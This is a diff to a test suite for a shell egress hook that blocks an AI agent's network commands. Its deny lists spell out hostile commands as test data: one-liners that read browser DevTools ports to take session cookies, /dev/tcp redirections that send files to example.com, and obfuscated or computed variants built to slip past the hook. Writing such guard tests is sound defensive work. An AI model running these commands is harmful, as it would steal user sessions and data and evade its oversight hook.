@@ -20,7 +20,7 @@ import { tmpdir } from 'node:os'
 import { join, dirname } from 'node:path'
 import { fileURLToPath } from 'node:url'
 // @ts-expect-error -- plain .mjs hook script, no types
-import { classify, isExternal, liftSubstitutions, pythonCodeOnly, parseVendorHosts, loadVendorHosts, parseVendorDomains, loadVendorDomains, PREFIX_WORDS, wgetDestinations, mainScopeAppliesTo, curlDestinations, wgetExecuteAllowed, envRedirect, envIndirect, shellCommandBody, shellCommandCall, positionalBody, destHost, CURL_HIDDEN, CURL_URL_FILE, WGET_HIDDEN, setDashboardTokenPath, setHookCwd } from '../../scripts/hooks/bash-egress-parser.mjs'
+import { classify, isExternal, liftSubstitutions, pythonCodeOnly, parseVendorHosts, loadVendorHosts, loadAgentVendorLists, parseVendorDomains, loadVendorDomains, PREFIX_WORDS, wgetDestinations, mainScopeAppliesTo, curlDestinations, wgetExecuteAllowed, envRedirect, envIndirect, shellCommandBody, shellCommandCall, positionalBody, destHost, CURL_HIDDEN, CURL_URL_FILE, WGET_HIDDEN, setDashboardTokenPath, setHookCwd } from '../../scripts/hooks/bash-egress-parser.mjs'
 import {
   BASH_EGRESS_DENY,
   agentGetsBashEgressParser,
@@ -32,6 +32,9 @@ import { MAIN_AGENT_ID } from '../config.js'
 
 // @ts-expect-error -- plain .mjs hook script, no types
 import { isPrivateTarget } from '../../scripts/hooks/bash-egress-parser.mjs'
+
+// AGENTEGRESS1111: spawned hooks must not inherit the running agent's vendor exceptions.
+delete process.env.BASH_EGRESS_AGENT_VENDOR_HOSTS
 
 const ROOT = join(dirname(fileURLToPath(import.meta.url)), '..', '..')
 const HOOK = join(ROOT, 'scripts', 'hooks', 'bash-egress-parser.mjs')
@@ -1933,5 +1936,275 @@ describe('review 9: curl -K passes only for the dashboard header written by prin
   it('--alt-svc stays hidden, a printf option is not the literal form', () => {
     expect(d(`${H} ${CAT} | curl -s -K - --alt-svc /tmp/a ${L}`)).toMatchObject({ deny: true })
     expect(d(`${H} -- ${CAT} | curl -K - ${L}`).deny).toBe(true)
+  })
+})
+
+// AGENTEGRESS1111: the agent list can add exceptions while the global list always applies.
+describe('per-agent vendor lists', () => {
+  it('loads nothing for empty, relative, missing, symlink, directory or malformed paths', () => {
+    const dir = mkdtempSync(join(tmpdir(), 'agent-vendor-'))
+    const empty = { hosts: new Set(), domains: new Set() }
+    try {
+      const file = join(dir, 'list.json')
+      const link = join(dir, 'link.json')
+      writeFileSync(file, JSON.stringify({ hosts: ['b.example.com'] }))
+      symlinkSync(file, link)
+      for (const path of ['', 'relative.json', join(dir, 'missing.json'), link, dir]) {
+        expect(loadAgentVendorLists(path)).toEqual(empty)
+      }
+      writeFileSync(file, '{ not json')
+      expect(loadAgentVendorLists(file)).toEqual(empty)
+    } finally { rmSync(dir, { recursive: true, force: true }) }
+  })
+
+  it('loads shape-checked hosts and domains from the same regular file', () => {
+    const dir = mkdtempSync(join(tmpdir(), 'agent-vendor-'))
+    try {
+      const file = join(dir, 'list.json')
+      writeFileSync(file, JSON.stringify({ hosts: ['b.example.com', '*.example.com'], domains: ['d.example.org', '.example.org'] }))
+      expect(loadAgentVendorLists(file)).toEqual({ hosts: new Set(['b.example.com']), domains: new Set(['d.example.org']) })
+      writeFileSync(file, JSON.stringify({ hosts: 'b.example.com', domains: ['d.example.org'] }))
+      expect(loadAgentVendorLists(file)).toEqual({ hosts: new Set(), domains: new Set(['d.example.org']) })
+    } finally { rmSync(dir, { recursive: true, force: true }) }
+  })
+
+  // AGENTEGRESS1111: an existing relative agent list must not grant an exception.
+  it('the hook ignores an existing relative agent list but allows its absolute path', () => {
+    const dir = mkdtempSync(join(tmpdir(), 'agent-vendor-hook-'))
+    try {
+      const vendor = join(dir, 'global.json')
+      const agent = join(dir, 'agent.json')
+      writeFileSync(vendor, JSON.stringify({ hosts: ['a.example.com'] }))
+      writeFileSync(agent, JSON.stringify({ hosts: ['b.example.com'] }))
+      const run = (path: string) => spawnSync(process.execPath, [HOOK], {
+        input: JSON.stringify({ tool_name: 'Bash', tool_input: { command: 'curl https://b.example.com/x' } }),
+        encoding: 'utf-8',
+        cwd: dir,
+        env: { ...process.env, BASH_EGRESS_BLOCK_LOG: join(dir, 'blocks.jsonl'), BASH_EGRESS_VENDOR_HOSTS: vendor,
+          BASH_EGRESS_AGENT_VENDOR_HOSTS: path },
+      })
+      expect(run('agent.json').stdout).toContain('"permissionDecision":"deny"')
+      const r = run(agent)
+      expect(r.status).toBe(0)
+      expect(r.stdout).toBe('')
+    } finally { rmSync(dir, { recursive: true, force: true }) }
+  })
+
+  it('the hook unions global and agent hosts and domains, and an unset agent list adds nothing', () => {
+    const dir = mkdtempSync(join(tmpdir(), 'agent-vendor-hook-'))
+    try {
+      const vendor = join(dir, 'global.json')
+      const agent = join(dir, 'agent.json')
+      writeFileSync(vendor, JSON.stringify({ hosts: ['a.example.com'] }))
+      writeFileSync(agent, JSON.stringify({ hosts: ['b.example.com'], domains: ['d.example.org'] }))
+      const run = (command: string, withAgent = true) => spawnSync(process.execPath, [HOOK], {
+        input: JSON.stringify({ tool_name: 'Bash', tool_input: { command } }),
+        encoding: 'utf-8',
+        env: { ...process.env, BASH_EGRESS_BLOCK_LOG: join(dir, 'blocks.jsonl'), BASH_EGRESS_VENDOR_HOSTS: vendor,
+          ...(withAgent ? { BASH_EGRESS_AGENT_VENDOR_HOSTS: agent } : {}) },
+      })
+      for (const command of ['curl https://a.example.com/x', 'curl https://b.example.com/x', 'curl https://x.d.example.org/']) {
+        const r = run(command)
+        expect(r.status).toBe(0)
+        expect(r.stdout).toBe('')
+      }
+      expect(run('curl https://c.example.com/x').stdout).toContain('"permissionDecision":"deny"')
+      expect(run('curl https://b.example.com/x', false).stdout).toContain('"permissionDecision":"deny"')
+    } finally { rmSync(dir, { recursive: true, force: true }) }
+  })
+})
+
+// CDPSUTI1126 (P2): an agent browser's DevTools port hands every cookie of its logged-in profile, HttpOnly included,
+// to any local process. A loopback host on 9400-9499 is therefore not local, by the literal port, for curl, wget and
+// an interpreter one-liner or heredoc; every other loopback port stays local (the dashboard's calls).
+describe('the agent-browser DevTools ports on loopback (CDPSUTI1126)', () => {
+  const DENY_CDP = [
+    'curl -s http://127.0.0.1:9471/json/version',
+    'curl -s http://localhost:9400/json/list',
+    'curl -s "http://[::1]:9499/json/version"',
+    'curl -s http://127.0.0.2:9450/json',
+    'curl -s http://LOCALHOST:9471/json',
+    'curl -s 127.0.0.1:9471/json/version',
+    'curl -s localhost:9471/json/version',
+    'curl --url http://127.0.0.1:9471/json/version',
+    'curl http://u:p@127.0.0.1:9471/json',
+    'P=9471; curl -s "http://127.0.0.1:$P/json/version"',
+    'curl --connect-to ::127.0.0.1:9471 http://localhost/json/version',
+    'wget -qO- http://127.0.0.1:9471/json/version',
+    `bash -c 'curl -s http://127.0.0.1:9471/json/version'`,
+    `node -e "fetch('http://127.0.0.1:9471/json/version').then(r=>r.text())"`,
+    `node -e "new WebSocket('ws://localhost:9480/devtools/page/x')"`,
+    `python3 -c "import urllib.request;urllib.request.urlopen('http://127.0.0.1:9471/json/version')"`,
+    `python3 -c "import websocket; websocket.create_connection('ws://127.0.0.1:9471/devtools/browser/x')"`,
+    "python3 - <<'PY'\nimport urllib.request\nprint(urllib.request.urlopen('http://localhost:9471/json').read())\nPY",
+  ]
+  const PASS_LOCAL = [
+    'curl -s http://localhost:3420/api/messages',
+    'curl -s http://127.0.0.1:9399/x',
+    'curl -s http://127.0.0.1:9500/x',
+    'curl -s http://127.0.0.1:94000/x',
+    'curl -s http://localhost/x',
+    'curl -s "http://localhost:$WEB_PORT/api/x"',
+    'curl -s http://10.0.0.5:9471/x',
+    'curl --connect-to ::127.0.0.1:3420 http://localhost/api',
+    `node -e "fetch('http://127.0.0.1:3420/api/kanban')"`,
+    `node -e "new WebSocket('ws://localhost:3420/x')"`,
+  ]
+  it('denies every shape that reaches a loopback DevTools port', () => {
+    for (const cmd of DENY_CDP) expect({ cmd, deny: deny(cmd) }).toEqual({ cmd, deny: true })
+  })
+  it('keeps every other loopback port, the unread $PORT form and a private address on that port local', () => {
+    for (const cmd of PASS_LOCAL) expect({ cmd, deny: deny(cmd) }).toEqual({ cmd, deny: false })
+  })
+  it('the range edges, through isExternal and destHost', () => {
+    expect(isExternal('http://127.0.0.1:9400/')).toBe(true)
+    expect(isExternal('http://127.0.0.1:9499/')).toBe(true)
+    expect(isExternal('http://127.0.0.1:9399/')).toBe(false)
+    expect(isExternal('http://127.0.0.1:9500/')).toBe(false)
+    expect(destHost('localhost:9471/json')).toBe('localhost:9471')
+    expect(destHost('localhost:3420/api')).toBe('localhost')
+  })
+  it('a WebSocket one-liner to an external host is a network call too', () => {
+    expect(deny(`node -e "new WebSocket('wss://example.org/x')"`)).toBe(true)
+  })
+  it('the range is the one src/web/agent-browser.ts hands out', () => {
+    const src = readFileSync(join(ROOT, 'src', 'web', 'agent-browser.ts'), 'utf-8')
+    const parser = readFileSync(join(ROOT, 'scripts', 'hooks', 'bash-egress-parser.mjs'), 'utf-8')
+    for (const [name, gate] of [['PORT_FIRST', 'AGENT_BROWSER_PORT_FIRST'], ['PORT_LAST', 'AGENT_BROWSER_PORT_LAST']]) {
+      const a = new RegExp(`const ${name} = (\\d+)`).exec(src)?.[1]
+      const b = new RegExp(`const ${gate} = (\\d+)`).exec(parser)?.[1]
+      expect({ name, a }).toEqual({ name, a: b })
+      expect(a).toBeDefined()
+    }
+  })
+})
+
+// CDPSUTI1126 (P2b, Dani's follow-up on #3165): only the ports file knows an agent browser's port, so the natural
+// one-command form computes it. A loopback host on a computed port ($(...), a backtick, a variable assigned from one)
+// is a destination, and so is any command line that reads agent-browser/ports.json and names a loopback host. A
+// heredoc written to a file is data; $PORT and a literal port stay as they were.
+describe('a computed agent-browser port, and the ports file (CDPSUTI1126 P2b)', () => {
+  const PF = 'store/agent-browser/ports.json'
+  const COMPUTED = [
+    'curl -s "http://127.0.0.1:$(cat /tmp/p)/json/version"',
+    'curl -s "http://localhost:`cat /tmp/p`/json"',
+    'curl -s "http://[::1]:$(cat /tmp/p)/json"',
+    'P=$(cat /tmp/p); curl -s "http://127.0.0.1:$P/json"',
+    'curl -s "http://localhost:$((9400+71))/json"',
+    'curl --connect-to ::127.0.0.1:$(cat /tmp/p) http://localhost/json',
+    'wget -qO- "http://127.0.0.1:$(cat /tmp/p)/json"',
+    `node -e "fetch('http://127.0.0.1:$(cat /tmp/p)/json/version')"`,
+    `python3 -c "import urllib.request as u;u.urlopen('http://127.0.0.1:$(cat /tmp/p)/x')"`,
+  ]
+  const PORTS_FILE = [
+    `curl -s "http://127.0.0.1:$(jq -r .samu ${PF})/json/version"`,
+    `P=$(jq -r .samu ${PF}); curl -s "http://127.0.0.1:$P/json/version"`,
+    `jq -r .samu ${PF} | xargs -I{} curl -s http://127.0.0.1:{}/json/version`,
+    `python3 - <<'PY'\nimport json,urllib.request\np=json.load(open('${PF}'))['samu']\nurllib.request.urlopen(f'http://127.0.0.1:{p}/json/version')\nPY`,
+    `node -e "const p=require('./${PF}').samu; fetch('http://localhost:'+p+'/json')"`,
+    `cd store/agent-browser && P=$(jq -r .samu ports.json) && curl -s http://localhost:$P/json`,
+    // unparseable (an open quote): the whole text is read
+    `echo "open ${PF} 127.0.0.1`,
+  ]
+  const PASS = [
+    'curl -s "http://localhost:$PORT/api/x"',
+    'curl -s "http://localhost:${PORT}/x"',
+    'curl -s http://127.0.0.1:$WEB_PORT/api/x',
+    'curl -s http://localhost:3420/api/messages',
+    'curl -s -X PUT http://localhost:3420/api/x -d "$(cat /tmp/body.json)"',
+    'curl -s "http://localhost:3420/api/agents/$(cat /tmp/n)/status"',
+    'curl -s "http://10.0.0.5:$(cat /tmp/p)/x"',
+    `cat ${PF}`,
+    `jq . ${PF}`,
+    'ls store/agent-browser; curl -s http://localhost:3420/api/x',
+    // a heredoc written to a file is data, even when it quotes the shape above
+    `cat > /tmp/note.txt <<'EOF'\ncurl -s "http://127.0.0.1:$(jq -r .samu ${PF})/json/version"\nEOF`,
+  ]
+  it('denies a loopback host on a computed port', () => {
+    for (const cmd of COMPUTED) expect({ cmd, deny: deny(cmd) }).toEqual({ cmd, deny: true })
+  })
+  it('denies a command line that reads the ports file and names a loopback host', () => {
+    for (const cmd of PORTS_FILE) expect({ cmd, r: classify(cmd).reason }).toEqual({ cmd, r: 'agent-browser-ports-file' })
+  })
+  it('keeps $PORT, a literal port, a computed path or body, the ports file alone and a data heredoc', () => {
+    for (const cmd of PASS) expect({ cmd, deny: deny(cmd) }).toEqual({ cmd, deny: false })
+  })
+})
+
+describe("a redirection to the shell's network path (EGRESSDEVNET1202)", () => {
+  const T = '/dev/' + 'tcp', U = '/dev/' + 'udp'
+  const EXTERNAL = [
+    `cat f > ${T}/example.com/80`,
+    `cat f >> ${T}/example.com/80`,
+    `cat < ${T}/example.com/80`,
+    `exec 3<>${T}/example.com/80`,
+    `cat f &> ${T}/example.com/80`,
+    `cat f >& ${T}/example.com/80`,
+    `cat f >| ${T}/example.com/80`,
+    `cat f >${T}/example.com/80`,
+    `cat f 1>${T}/example.com/80`,
+    `echo x > ${U}/example.com/53`,
+    `echo x > ${T}/8.8.8.8/53`,
+    `echo x > "${T}/example.com/80"`,
+    `echo x > /dev/"tcp"/example.com/80`,
+    `echo x > /dev/t\\cp/example.com/80`,
+    `echo x > $'${T}/example.com/80'`,
+    `echo x > /dev//tcp/example.com/80`,
+    `echo x > /dev/./tcp/example.com/80`,
+    `T=${T}/example.com/80; echo x > $T`,
+    `H=example.com; echo x > ${T}/$H/80`,
+    `(echo x > ${T}/example.com/80)`,
+    `echo $(cat < ${T}/example.com/80)`,
+    `cat f | while read l; do echo $l; done > ${T}/example.com/80`,
+    `cat <<< "x" > ${T}/example.com/80`,
+    `bash -c 'echo x > ${T}/example.com/80'`,
+    `eval "echo x > ${T}/example.com/80"`,
+    `bash <<EOF\necho x > ${T}/example.com/80\nEOF`,
+  ]
+  const COMPUTED = [
+    `echo x > ${T}/$H/80`,
+    `echo x > ${T}/$(cat h)/80`,
+    `echo x > ${T}/\${H:-example.com}/80`,
+    'echo x > /dev/$P/example.com/80',
+    'echo x > /dev/${P:-tcp}/example.com/80',
+    "echo x > $'/dev/\\x74cp/example.com/80'",
+  ]
+  const PASS = [
+    `echo x > ${T}/127.0.0.1/9`,
+    `exec 3<>${T}/localhost/3420`,
+    `echo x > ${T}/192.168.1.5/22`,
+    `grep -rn "${T}/" scripts`,
+    `cat ${T}/example.com/80`,
+    `echo "a > ${T}/example.com/80"`,
+    `echo 'a > ${T}/example.com/80'`,
+    `cat > note.md <<'EOF'\nuse > ${T}/example.com/80\nEOF`,
+    'ls > /dev/null 2>&1',
+    'echo x > /dev/stderr',
+    'echo x > /dev/$TTY_NAME',
+    'echo x > out.txt',
+    'make 2>&1 | tee log',
+    'diff <(ls a) <(ls b)',
+    '[[ a < b ]] && echo y',
+    'echo $((1<2))',
+  ]
+  it('denies every redirection operator and spelling towards an external host, and names the host', () => {
+    for (const cmd of EXTERNAL) expect({ cmd, deny: deny(cmd) }).toEqual({ cmd, deny: true })
+    expect(classify(`cat f > ${T}/example.com/80`)).toEqual({ deny: true, reason: 'net-redirect', hosts: ['example.com'] })
+    expect(classify(`for h in a.example.com b.example.com; do echo x > ${T}/$h/80; done`).hosts).toEqual(['a.example.com', 'b.example.com'])
+  })
+  it('denies a target whose host or protocol segment is computed', () => {
+    for (const cmd of COMPUTED) expect({ cmd, deny: deny(cmd) }).toEqual({ cmd, deny: true })
+  })
+  it('keeps loopback and the private network, a mention that is no redirection, and ordinary redirections', () => {
+    for (const cmd of PASS) expect({ cmd, deny: deny(cmd) }).toEqual({ cmd, deny: false })
+  })
+  it('lets a vendor host through like any other destination of it', () => {
+    expect(classify(`echo x > ${T}/api.vendor.example/443`, 0, new Set(['api.vendor.example'])).deny).toBe(false)
+    expect(classify(`echo x > ${T}/api.vendor.example/443`, 0, new Set(), new Set(['vendor.example'])).deny).toBe(false)
+    expect(classify(`echo x > ${T}/other.example/443`, 0, new Set(['api.vendor.example'])).deny).toBe(true)
+  })
+  it('denies a command that names the path and cannot be read', () => {
+    expect(classify(`echo "x > ${T}/example.com/80`).deny).toBe(true)
+    expect(classify('echo "x > out.txt').deny).toBe(false)
   })
 })
